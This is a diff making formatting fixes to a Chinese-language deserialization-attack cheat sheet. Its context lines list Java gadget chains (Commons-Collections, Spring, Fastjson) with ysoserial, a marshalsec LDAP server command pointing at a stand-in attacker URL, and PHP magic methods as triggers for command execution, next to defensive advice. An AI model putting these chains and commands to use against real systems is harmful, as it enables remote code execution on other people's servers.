@@ -25,7 +25,7 @@ Base64:   rO0AB (编码后头部)
 **利用链速查**
 
 | 利用链 | 依赖库 | 触发方式 | 工具 |
-|--------|--------|----------|------|
+| -------- | -------- | ---------- | ------ |
 | Commons-Collections | commons-collections 3.x/4.x | InvokerTransformer | ysoserial |
 | Spring | spring-core + spring-beans | MethodInvokeTypeProvider | ysoserial |
 | Fastjson | fastjson < 1.2.68 | `@type` autoType | 手工/专用工具 |
@@ -66,7 +66,7 @@ java -cp marshalsec.jar marshalsec.jndi.LDAPRefServer "http://attacker/#Exploit"
 **魔术方法利用链**
 
 | 方法 | 触发时机 | 利用方式 |
-|------|----------|----------|
+| ------ | ---------- | ---------- |
 | `__wakeup()` | unserialize()调用时 | 属性覆盖→危险操作 |
 | `__destruct()` | 对象销毁时 | 文件删除/写入/命令执行 |
 | `__toString()` | 对象被当字符串使用 | 拼接进危险函数 |
@@ -148,4 +148,3 @@ ObjectInputStream ois = new ObjectInputStream(input) {
 - **通用**: 避免原生序列化格式传输数据，统一使用JSON；对反序列化入口做签名/HMAC校验
 
 ---
-
